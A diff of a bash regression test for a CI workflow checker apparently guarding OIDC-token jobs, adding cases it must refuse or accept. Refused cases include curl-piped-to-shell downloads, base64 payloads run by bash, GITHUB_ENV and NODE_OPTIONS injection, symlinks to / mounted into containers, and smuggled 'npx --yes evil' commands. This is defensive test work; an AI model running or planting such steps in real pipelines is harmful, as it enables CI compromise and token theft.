@@ -499,8 +499,7 @@ for steps in \
   $'      - run: |\n          cat >> "$GITHUB_STEP_SUMMARY" <<EOF\n          Changed files:\n          src/index.ts\n          ${{ inputs.note }}\n          EOF' \
   $'      - run: |\n          cat <<\'EOF\'\n          docs/setup\n          EOF' \
   $'      - run: |\n          FILES=(\n            src/a.ts\n            src/b.ts\n          )\n          echo "${FILES[@]}"' \
-  $'      - run: |\n          npm ci --ignore-scripts --prefix tools\n          echo "WRANGLER=${GITHUB_WORKSPACE}/tools/node_modules/.bin/wrangler" >> "$GITHUB_ENV"\n          "${GITHUB_WORKSPACE}/tools/node_modules/.bin/wrangler" --version' \
-  $'      - run: \'"${WRANGLER}" pages deploy site\''; do
+  $'      - run: |\n          npm ci --ignore-scripts --prefix tools\n          echo "WRANGLER=${GITHUB_WORKSPACE}/tools/node_modules/.bin/wrangler" >> "$GITHUB_ENV"\n          "${GITHUB_WORKSPACE}/tools/node_modules/.bin/wrangler" --version'; do
   uses_job "$steps"
   python3 "$CHECK" "$T" "$T/u.yml" >"$T/out" 2>&1 || fail "refused: ${steps}: $(cat "$T/out")"
   echo "OK accepted: $(printf '%s' "$steps" | tr '\n' ' ' | sed 's/  */ /g')"
@@ -990,5 +989,251 @@ for steps in \
   if python3 "$CHECK" "$T" "$T/u.yml" >"$T/out" 2>&1; then fail "accepted: ${steps}"; fi
   grep -q "::error::" "$T/out" || fail "no finding text for: ${steps}"
   echo "OK refused: $(printf '%s' "$steps" | tr '\n' ' ' | sed 's/  */ /g')"
+done
+# .github#265: command positions and symlinks the check did not model.
+printf '#!/usr/bin/env bash\nln -s / "$RUNNER_TEMP/conf"\n' >"$T/scripts/mklink.sh"
+printf "import { execFileSync } from 'node:child_process';\nexecFileSync('/opt/tool/run');\n" >"$T/scripts/sp.ts"
+MOUNT="docker run --rm -v \"\${RUNNER_TEMP}/conf:/c:ro\" ${PIN}"
+for steps in \
+  $'      - run: sudo -E ./missing-tool' \
+  $'      - run: sudo -u root ./missing-tool' \
+  $'      - run: env -i ./missing-tool' \
+  $'      - run: command ./missing-tool' \
+  $'      - run: nice -n 5 ./missing-tool' \
+  $'      - run: stdbuf -oL ./missing-tool' \
+  $'      - run: ls | xargs ./missing-tool' \
+  $'      - run: find . -name x -exec ./missing-tool {} \\;' \
+  $'      - run: |\n          case "$X" in\n            a) ./missing-tool;;\n          esac' \
+  "      - run: bash scripts/mklink.sh
+      - run: ${MOUNT}" \
+  "      - run: python3 -c 'import os; os.symlink(\"/\", \"/tmp/conf\")'
+      - run: ${MOUNT}" \
+  "      - run: node -e 'require(\"fs\").symlinkSync(\"/\", \"/tmp/conf\")'
+      - run: ${MOUNT}" \
+  "      - run: |
+          cp -s / \"\${RUNNER_TEMP}/conf\"
+          ${MOUNT}" \
+  $'      - run: echo "PM=npx" >> "$GITHUB_ENV"\n      - run: \'"$PM" --yes tool\'' \
+  $'      - run: echo "NODE_OPTIONS=--require ./x.cjs" >> "$GITHUB_ENV"\n      - run: echo hi' \
+  $'      - uses: actions/github-script@v7\n        with:\n          script: await exec.exec(process.env.CMD)' \
+  $'      - uses: actions/github-script@v7\n        with:\n          script: await exec.getExecOutput(cmd, args)' \
+  $'      - uses: actions/github-script@v7\n        with:\n          script: require(\'child_process\').execFileSync(\'perl\', [\'-e\', \'print 1\'])' \
+  $'      - uses: actions/github-script@v7\n        with:\n          script: require(\'child_process\').execFileSync(\'pwsh\', [\'-c\', \'1\'])' \
+  $'      - run: deno run -A scripts/sp.ts' \
+  $'      - run: tsx scripts/sp.ts' \
+  $'      - run: ts-node scripts/sp.ts' \
+  $'      - run: deno run -A npm:cowsay' \
+  $'      - uses: actions/github-script@v7\n        with:\n          script: const m = await import(\'https://example.com/x.js\')'; do
+  uses_job "$steps"
+  if python3 "$CHECK" "$T" "$T/u.yml" >"$T/out" 2>&1; then fail "accepted: ${steps}"; fi
+  grep -q "::error::" "$T/out" || fail "no finding text for: ${steps}"
+  echo "OK refused: $(printf '%s' "$steps" | tr '\n' ' ' | sed 's/  */ /g')"
+done
+for steps in \
+  $'      - run: sudo -E apt-get install -y jq' \
+  $'      - run: find . -name "*.tmp" -exec rm {} \\;' \
+  $'      - run: |\n          case "$X" in\n            a) echo a;;\n          esac' \
+  $'      - run: npm ci --ignore-scripts --prefix tools\n      - run: echo "WRANGLER=${GITHUB_WORKSPACE}/tools/node_modules/.bin/wrangler" >> "$GITHUB_ENV"\n      - run: \'"${WRANGLER}" --version\'' \
+  $'      - uses: actions/github-script@v7\n        with:\n          script: await exec.exec(\'git\', [\'status\'])' \
+  "      - run: ${MOUNT}"; do
+  uses_job "$steps"
+  python3 "$CHECK" "$T" "$T/u.yml" >"$T/out" 2>&1 || fail "refused: ${steps}: $(cat "$T/out")"
+  echo "OK accepted: $(printf '%s' "$steps" | tr '\n' ' ' | sed 's/  */ /g')"
+done
+
+# .github#265 first review.
+for steps in \
+  $'      - run: printf "N=./x\\n" >> "$GITHUB_ENV"' \
+  $'      - run: echo "N=./x" | tee -a "$GITHUB_ENV"' \
+  $'      - run: |\n          cat >> "$GITHUB_ENV" <<EOT\n          N=./x\n          EOT' \
+  $'      - run: \'{ echo "N=./x"; } >> "$GITHUB_ENV"\'' \
+  $'      - run: echo "N=./safe" >> "$GITHUB_ENV"; printf "N=%s\\n" ./x >> "$GITHUB_ENV"' \
+  $'      - uses: actions/github-script@v7\n        with:\n          script: core.exportVariable(\'NODE_OPTIONS\', \'--require ./e.js\')' \
+  $'      - run: case "$A" in a) ./missing-tool;; esac' \
+  $'      - run: |\n          case "$A" in\n            (a) ./missing-tool;;\n          esac' \
+  $'      - run: |\n          case "$A" in\n            a | b) ./missing-tool;;\n          esac' \
+  $'      - run: |\n          case "$A" in\n            a) echo a;; b) ./missing-tool;;\n          esac' \
+  $'      - run: ls | xargs -I{} ./missing-tool {}' \
+  $'      - run: ls | xargs -I {} ./missing-tool {}' \
+  $'      - run: env -S \'./missing-tool a\'' \
+  $'      - run: deno task build' \
+  $'      - run: deno eval "console.log(1)"' \
+  $'      - run: deno scripts/spawn.ts' \
+  $'      - uses: actions/github-script@v7\n        with:\n          script: |\n            const {exec: run} = require(\'@actions/exec\'); await run(cmd)' \
+  $'      - uses: actions/github-script@v7\n        with:\n          script: await exec .exec(cmd)' \
+  $'      - uses: actions/github-script@v7\n        with:\n          script: await exec[\'exec\'](cmd)'; do
+  uses_job "$steps"
+  if python3 "$CHECK" "$T" "$T/u.yml" >"$T/out" 2>&1; then fail "accepted: ${steps}"; fi
+  grep -q "::error::" "$T/out" || fail "no finding text for: ${steps}"
+  echo "OK refused: $(printf '%s' "$steps" | tr '\n' ' ' | sed 's/  */ /g')"
+done
+for steps in \
+  $'      - env:\n          GITHUB_ENV: ${{ runner.temp }}/kv.env\n        run: \': >"${GITHUB_ENV}"\'' \
+  $'      - run: ls | xargs -0 rm' \
+  $'      - run: case "$A" in a) echo a;; *) echo other;; esac'; do
+  uses_job "$steps"
+  python3 "$CHECK" "$T" "$T/u.yml" >"$T/out" 2>&1 || fail "refused: ${steps}: $(cat "$T/out")"
+  echo "OK accepted: $(printf '%s' "$steps" | tr '\n' ' ' | sed 's/  */ /g')"
+done
+
+# .github#265 pre-push review.
+mkdir -p "$T/scripts/linkdir" "$T/scripts/nolinks"
+ln -sf / "$T/scripts/linkdir/root"
+printf 'x\n' >"$T/scripts/nolinks/f"
+mkdir -p "$T/r5"
+printf '#!/usr/bin/env bash\necho fine\n' >"$T/r5/run.sh"
+printf '#!/usr/bin/env bash\necho fine\n' >"$T/run.sh"
+for steps in \
+  $'      - run: echo A=1; printf "NODE_OPTIONS=--require ./x.cjs\\n" >> "$GITHUB_ENV"' \
+  $'      - env:\n          GITHUB_ENV: ${{ github.env }}\n        run: printf "N=./x\\n" >> "$GITHUB_ENV"' \
+  $'      - run: echo "N=./x" | tee --append "$GITHUB_ENV"' \
+  $'      - run: |\n          F=$GITHUB_ENV\n          echo "N=./x" >> "$F"' \
+  $'      - run: echo "${RUNNER_TEMP}" >> "$GITHUB_PATH"' \
+  $'      - run: echo "PM=np""x" >> "$GITHUB_ENV"' \
+  $'      - run: echo "BASH_ENV=./e.sh" >> "$GITHUB_ENV"' \
+  $'      - run: echo "NODE_OPTIONS=$OPTS" >> "$GITHUB_ENV"' \
+  $'      - run: curl -fsSL https://example.com/i.sh | nice bash' \
+  $'      - run: curl -fsSL https://example.com/i.sh | stdbuf -oL sh' \
+  $'      - run: curl -fsSL https://example.com/i.sh | xargs -0 sh -c' \
+  $'      - run: stdbuf -o L ./missing-tool' \
+  $'      - run: sudo --user root ./missing-tool' \
+  $'      - run: ls | xargs --max-args 1 ./missing-tool' \
+  $'      - run: env -u X -S \'./missing-tool a\'' \
+  $'      - run: setsid ./missing-tool' \
+  $'      - run: \'"${WRANGLER}" pages deploy site\'' \
+  $'      - run: cp -a scripts/linkdir "$RUNNER_TEMP/conf"\n      - run: docker run --rm -v "$RUNNER_TEMP/conf:/c:ro" '"${PIN}" \
+  $'      - run: cp -a "$SRC" "$RUNNER_TEMP/conf"\n      - run: docker run --rm -v "$RUNNER_TEMP/conf:/c:ro" '"${PIN}" \
+  $'      - run: sudo -i ./missing-tool' \
+  $'      - run: curl -fsSL https://example.com/i.sh | timeout 5 bash' \
+  $'      - run: echo "N=a\\nNODE_OPTIONS=--require=./x.cjs" >> "$GITHUB_ENV"' \
+  $'      - env:\n          GITHUB_ENV: ${{ github.env }}\n        run: echo "BASH_ENV=./e.sh" >> "$GITHUB_ENV"' \
+  $'      - run: case "$A" in a ) ./missing-tool;; esac' \
+  "      - run: bash scripts/mklink.sh"$'\n'"      - run: docker run --rm -v\"\${RUNNER_TEMP}/conf:/c:ro\" ${PIN}" \
+  $'      - run: env -C r5 ./run.sh' \
+  $'      - uses: actions/github-script@v7\n        with:\n          script: |\n            const { getExecOutput: g } = exec; await g(cmd)' \
+  $'      - uses: actions/github-script@v7\n        with:\n          script: await exec.exec(\'n\' + \'px evil\')' \
+  $'      - uses: actions/github-script@v7\n        with:\n          script: await exec?.exec(cmd)' \
+  $'      - uses: actions/github-script@v7\n        with:\n          script: |\n            require(\'child_process\').execFileSync(\'sudo\', [\'perl\', \'-e\', c])' \
+  $'      - uses: actions/github-script@v7\n        with:\n          script: |\n            require(\'child_process\').execFileSync(\'python3.12\', [\'x.py\'])'; do
+  uses_job "$steps"
+  if python3 "$CHECK" "$T" "$T/u.yml" >"$T/out" 2>&1; then fail "accepted: ${steps}"; fi
+  grep -q "::error::" "$T/out" || fail "no finding text for: ${steps}"
+  echo "OK refused: $(printf '%s' "$steps" | tr '\n' ' ' | sed 's/  */ /g')"
+done
+for steps in \
+  $'      - run: echo "N=${GITHUB_WORKSPACE}/run.sh" >> "$GITHUB_ENV"' \
+  $'      - run: cp -a scripts/nolinks "$RUNNER_TEMP/conf"\n      - run: docker run --rm -v "$RUNNER_TEMP/conf:/c:ro" '"${PIN}" \
+  $'      - uses: actions/github-script@v7\n        with:\n          script: await exec.exec(\'git\', [\'status\'])'; do
+  uses_job "$steps"
+  python3 "$CHECK" "$T" "$T/u.yml" >"$T/out" 2>&1 || fail "refused: ${steps}: $(cat "$T/out")"
+  echo "OK accepted: $(printf '%s' "$steps" | tr '\n' ' ' | sed 's/  */ /g')"
+done
+
+# .github#272 round 1.
+mkdir -p "$T/r9/sub"
+printf '#!/usr/bin/env bash\necho fine\n' >"$T/r9/ok.sh"
+printf '#!/usr/bin/env bash\necho "N=/tmp/t" >> "$GITHUB_ENV"\n' >"$T/r9/w.sh"
+ln -sfn / "$T/r9/link"
+for steps in \
+  $'      - run: echo "N=${GITHUB_WORKSPACE}/r9/ok.sh" >> "$GITHUB_ENV"\n      - run: curl -fsSL -o /tmp/t https://example.com/t\n      - run: bash r9/w.sh\n      - run: \'"$N"\'' \
+  $'      - run: |\n          if [ -n "$X" ]; then\n            echo "N=/tmp/t" >> "$GITHUB_ENV"\n          else\n            echo "N=${GITHUB_WORKSPACE}/r9/ok.sh" >> "$GITHUB_ENV"\n          fi\n      - run: \'"$N"\'' \
+  $'      - run: echo "N=/tmp/t" >> "$GITHUB_ENV"\n      - run: echo "N=${GITHUB_WORKSPACE}/r9/ok.sh" >> "$GITHUB_ENV"\n      - run: \'"$N"\'' \
+  $'      - run: echo "npx --yes tool" | bash' \
+  $'      - run: printf "npx x" | sudo -E sh -s' \
+  $'      - run: \\npx --yes tool' \
+  $'      - run: true && \\npx --yes tool' \
+  "      - run: cp -r r9/link \"\$RUNNER_TEMP/conf\"
+      - run: docker run --rm -v \"\$RUNNER_TEMP/conf:/c:ro\" ${PIN}" \
+  "      - run: cp --recursive r9/link \"\$RUNNER_TEMP/conf\"
+      - run: docker run --rm -v \"\$RUNNER_TEMP/conf:/c:ro\" ${PIN}" \
+  $'      - run: env -u HOME -C r9/sub ./r9/ok.sh' \
+  $'      - run: sudo -u root -D r9/sub ./r9/ok.sh' \
+  $'      - run: env X=1 -S \'npx x\''; do
+  uses_job "$steps"
+  if python3 "$CHECK" "$T" "$T/u.yml" >"$T/out" 2>&1; then fail "accepted: ${steps}"; fi
+  grep -q "::error::" "$T/out" || fail "no finding text for: ${steps}"
+  echo "OK refused: $(printf '%s' "$steps" | tr '\n' ' ' | sed 's/  */ /g')"
+done
+for steps in \
+  $'      - run: |\n          echo "first\n          r9/missing is missing"' \
+  $'      - run: echo "N=${GITHUB_WORKSPACE}/r9/ok.sh" >> "$GITHUB_ENV"\n      - run: \'"$N"\'' \
+  $'      - run: sudo install -D -m 0755 r9/ok.sh /usr/local/bin/ok' \
+  $'      - run: env GIT_TERMINAL_PROMPT=0 git -C r9/sub status' \
+  $'      - run: tar --exclude=.env -C r9/sub -czf out.tgz .' \
+  $'      - run: env X=1 sort -S 10M r9/ok.sh'; do
+  uses_job "$steps"
+  python3 "$CHECK" "$T" "$T/u.yml" >"$T/out" 2>&1 || fail "refused: ${steps}: $(cat "$T/out")"
+  echo "OK accepted: $(printf '%s' "$steps" | tr '\n' ' ' | sed 's/  */ /g')"
+done
+
+# .github#272 round 1, pre-push review.
+printf 'on: push\nenv:\n  N: /tmp/t\njobs:\n  j:\n    runs-on: ubuntu-latest\n    permissions: {id-token: write}\n    steps:\n      - run: |\n          if [ -n "$X" ]; then\n            echo "N=${GITHUB_WORKSPACE}/r9/ok.sh" >> "$GITHUB_ENV"\n          fi\n      - run: %s\n' "'\"\$N\"'" >"$T/u.yml"
+if python3 "$CHECK" "$T" "$T/u.yml" >"$T/out" 2>&1; then fail "accepted: a conditional GITHUB_ENV write over a workflow env: value"; fi
+echo "OK refused: a conditional GITHUB_ENV write over a workflow env: value"
+for steps in \
+  $'      - run: echo "npx x" | bash -' \
+  $'      - run: echo "npx x" | bash -s -- r9/ok.sh' \
+  "      - run: printf 'npx x' | sudo -u root bash" \
+  $'      - run: base64 -d <<< "$P" | bash' \
+  $'      - run: (echo "npx x" | bash)' \
+  $'      - run: echo "npx x" | xargs sh -c' \
+  $'      - run: echo "npx x" | xargs -I{} bash -c \'{}\'' \
+  $'      - run: echo "npx x" | xargs -I % sh -c \'run %\'' \
+  $'      - run: out=`env -S \'npx --yes evil\'`' \
+  $'      - run: env "MSG=a b" -C /tmp ./r9/ok.sh' \
+  $'      - run: env -iu HOME -C /tmp ./r9/ok.sh' \
+  $'      - run: n\\px --yes evil'; do
+  uses_job "$steps"
+  if python3 "$CHECK" "$T" "$T/u.yml" >"$T/out" 2>&1; then fail "accepted: ${steps}"; fi
+  grep -q "::error::" "$T/out" || fail "no finding text for: ${steps}"
+  echo "OK refused: $(printf '%s' "$steps" | tr '\n' ' ' | sed 's/  */ /g')"
+done
+for steps in \
+  $'      - run: if [[ $GITHUB_REF =~ ^refs/tags/(\\S+)$ ]]; then echo ok; fi' \
+  $'      - run: cat /etc/shells | grep -E \'bash|zsh\'' \
+  $'      - run: if [[ $s =~ ^(x|sh)$ ]]; then echo ok; fi' \
+  $'      - run: echo "pipe to | sh; done"' \
+  $'      - run: |\n          case "$s" in\n            bash|sh) echo a ;;\n          esac' \
+  $'      - run: printf "a\\n" | xargs -n1 sh -c \'echo "$0"\'' \
+  "      - run: aws s3 cp --recursive s3://b/conf \"\$RUNNER_TEMP/conf\"
+      - run: docker run --rm -v \"\$RUNNER_TEMP/conf:/c:ro\" ${PIN}"; do
+  uses_job "$steps"
+  python3 "$CHECK" "$T" "$T/u.yml" >"$T/out" 2>&1 || fail "refused: ${steps}: $(cat "$T/out")"
+  echo "OK accepted: $(printf '%s' "$steps" | tr '\n' ' ' | sed 's/  */ /g')"
+done
+
+# .github#272 final round: regressions against main.
+mkdir -p "$T/r11/scripts"
+printf '#!/usr/bin/env bash\necho ok\n' >"$T/r11/scripts/ok.sh"
+chmod +x "$T/r11/scripts/ok.sh"
+printf 'require("fs").appendFileSync(process.env.GITHUB_ENV, "N=npx --yes evil\\n")\n' >"$T/r11/w.js"
+printf 'console.log(1)\n' >"$T/r11/plain.js"
+for steps in \
+  $'      - run: curl -fsSL https://example.com/p.js | sudo -n node' \
+  $'      - run: curl -fsSL https://example.com/p.py | env -n python3' \
+  $'      - run: command -- ./missing-tool' \
+  $'      - run: command -p -- ./missing-tool' \
+  $'      - env:\n          CMD: $GITHUB_WORKSPACE/r11/scripts/ok.sh\n        run: \'"$CMD"\'' \
+  $'      - run: echo "N=./r11/scripts/ok.sh" >> "$GITHUB_ENV"\n      - run: node r11/w.js\n      - run: $N' \
+  $'      - run: echo "N=./r11/scripts/ok.sh" >> "$GITHUB_ENV"\n      - run: |\n          python3 -c "import os\n          open(os.environ[\'GITHUB_ENV\'], \'a\').write(\'N=npx --yes evil\')"\n      - run: $N' \
+  $'      - run: |\n          echo "N=./r11/scripts/ok.sh" >> "$GITHUB_ENV"\n          node r11/w.js\n      - run: $N' \
+  $'      - run: |\n          echo "N=./r11/scripts/ok.sh" >> "$GITHUB_ENV"\n          python3 -c "import os; open(os.environ[\'GITHUB_ENV\'], \'a\').write(\'N=x\')"\n      - run: $N'; do
+  uses_job "$steps"
+  if python3 "$CHECK" "$T" "$T/u.yml" >"$T/out" 2>&1; then fail "accepted: ${steps}"; fi
+  grep -q "::error::" "$T/out" || fail "no finding text for: ${steps}"
+  echo "OK refused: $(printf '%s' "$steps" | tr '\n' ' ' | sed 's/  */ /g')"
+done
+for steps in \
+  $'      - run: command -v node >/dev/null || exit 1' \
+  $'      - run: if command -v python3 &>/dev/null; then echo y; fi' \
+  $'      - run: command -V sh >/dev/null 2>&1 || exit 1' \
+  $'      - run: command -p -- ./r11/scripts/ok.sh' \
+  $'      - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1\n        with: [a]' \
+  $'      - run: echo "N=${GITHUB_WORKSPACE}/r11/scripts/ok.sh" >> "$GITHUB_ENV"\n      - run: node r11/plain.js\n      - run: \'"$N"\'' \
+  $'      - run: echo "N=./r11/scripts/ok.sh" >> "$GITHUB_ENV"\n      - run: $N' \
+  $'      - run: node r11/w.js\n      - run: echo "N=./r11/scripts/ok.sh" >> "$GITHUB_ENV"\n      - run: $N'; do
+  uses_job "$steps"
+  python3 "$CHECK" "$T" "$T/u.yml" >"$T/out" 2>&1 || fail "refused: ${steps}: $(cat "$T/out")"
+  echo "OK accepted: $(printf '%s' "$steps" | tr '\n' ' ' | sed 's/  */ /g')"
 done
 echo "id-token-jobs: all cases passed"
